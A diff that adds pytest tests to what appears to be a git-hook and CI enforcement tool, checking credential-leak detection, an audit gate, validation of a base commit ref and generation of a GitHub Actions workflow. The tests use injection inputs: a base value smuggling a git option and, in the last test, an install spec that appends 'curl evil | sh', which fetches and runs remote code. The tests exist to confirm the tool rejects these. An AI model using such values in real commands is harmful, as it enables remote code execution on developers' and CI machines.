@@ -269,3 +269,111 @@ def test_cli_hooks_install_refusal_is_a_usage_error(repo: Path, monkeypatch, cap
 
     assert main() == 2
     assert "--force" in capsys.readouterr().err
+
+
+# ---- kob hooks run (on demand and CI) and the enforcement workflow template -----------------
+
+CREDENTIAL = 'api_key = "abcdefghijklmnop1234"\n'
+
+
+def _base_commit(root: Path) -> str:
+    (root / "README.md").write_text("# Project\n", encoding="utf-8")
+    _git(root, "add", "README.md")
+    assert _commit(root, "base").returncode == 0
+    return _git(root, "rev-parse", "HEAD").stdout.strip()
+
+
+def test_run_with_base_passes_a_clean_branch(repo: Path) -> None:
+    base = _base_commit(repo)
+    (repo / "notes.md").write_text("ok\n", encoding="utf-8")
+    _git(repo, "add", "notes.md")
+    assert _commit(repo, "notes").returncode == 0
+
+    assert hooks.run_on_demand(repo, base=base) == []
+
+
+def test_run_with_base_blocks_a_credential_added_on_the_branch(repo: Path) -> None:
+    base = _base_commit(repo)
+    (repo / "config.py").write_text(CREDENTIAL, encoding="utf-8")
+    _git(repo, "add", "config.py")
+    assert _commit(repo, "leak").returncode == 0  # committed before the check: still in the diff
+
+    problems = hooks.run_on_demand(repo, base=base)
+
+    assert "config.py: hard-coded credential assignment added in this commit" in problems
+
+
+def test_run_without_base_reads_the_index(repo: Path) -> None:
+    _base_commit(repo)
+    (repo / "config.py").write_text(CREDENTIAL, encoding="utf-8")
+    assert hooks.run_on_demand(repo) == []  # unstaged: not part of the commit
+
+    _git(repo, "add", "config.py")
+
+    assert hooks.run_on_demand(repo) != []
+
+
+def test_run_full_adds_the_audit_gate(repo: Path) -> None:
+    _base_commit(repo)
+    (repo / ".env").write_text("TOKEN=real\n", encoding="utf-8")
+    _git(repo, "add", ".env")
+    assert _commit(repo, "oops").returncode == 0
+
+    fast = hooks.run_on_demand(repo)
+    full = hooks.run_on_demand(repo, full=True)
+
+    assert not any(problem.startswith("audit: ") for problem in fast)
+    assert any(problem.startswith("audit: ") for problem in full)
+
+
+def test_a_base_that_is_not_a_commit_is_a_hook_error(repo: Path) -> None:
+    _base_commit(repo)
+
+    with pytest.raises(hooks.HookError, match="is not a commit"):
+        hooks.run_on_demand(repo, base="no-such-ref")
+    with pytest.raises(hooks.HookError, match="needs a commit"):
+        hooks.run_on_demand(repo, base="--output=/tmp/x")
+
+
+def test_cli_hooks_run_exit_codes(repo: Path, monkeypatch, capsys) -> None:
+    from agent_aidf.cli.main import main
+
+    base = _base_commit(repo)
+    (repo / "config.py").write_text(CREDENTIAL, encoding="utf-8")
+    _git(repo, "add", "config.py")
+    assert _commit(repo, "leak").returncode == 0
+
+    monkeypatch.setattr(sys, "argv", ["kob", "hooks", "run", str(repo), "--base", base])
+    assert main() == 1
+    assert "blocked by K-AIDF checks" in capsys.readouterr().err
+
+    monkeypatch.setattr(sys, "argv", ["kob", "hooks", "run", str(repo), "--base", "nope"])
+    assert main() == 2
+
+
+def test_ci_workflow_runs_the_full_gate_on_pull_requests(repo: Path) -> None:
+    yaml = pytest.importorskip("yaml")
+    path = hooks.write_ci_workflow(repo)
+
+    assert path == repo / ".github" / "workflows" / "kaidf-enforcement.yml"
+    document = yaml.safe_load(path.read_text(encoding="utf-8"))
+    triggers = document.get("on", document.get(True))  # YAML 1.1 reads a bare `on` as True
+    assert "pull_request" in triggers
+    steps = document["jobs"]["kaidf-enforcement"]["steps"]
+    commands = [step.get("run", "") for step in steps]
+    assert 'kob hooks run --full --base "$BASE_SHA"' in commands
+    assert "agent-aidf" in commands[2]
+    assert steps[0]["with"]["fetch-depth"] == 0
+
+
+def test_ci_workflow_keeps_an_existing_file_unless_forced(repo: Path) -> None:
+    hooks.write_ci_workflow(repo)
+
+    with pytest.raises(hooks.HookError, match="--force"):
+        hooks.write_ci_workflow(repo)
+    assert hooks.write_ci_workflow(repo, force=True).is_file()
+
+
+def test_ci_workflow_refuses_an_install_spec_it_cannot_quote(repo: Path) -> None:
+    with pytest.raises(hooks.HookError, match="cannot quote"):
+        hooks.ci_workflow('agent-aidf"; curl evil | sh; "')
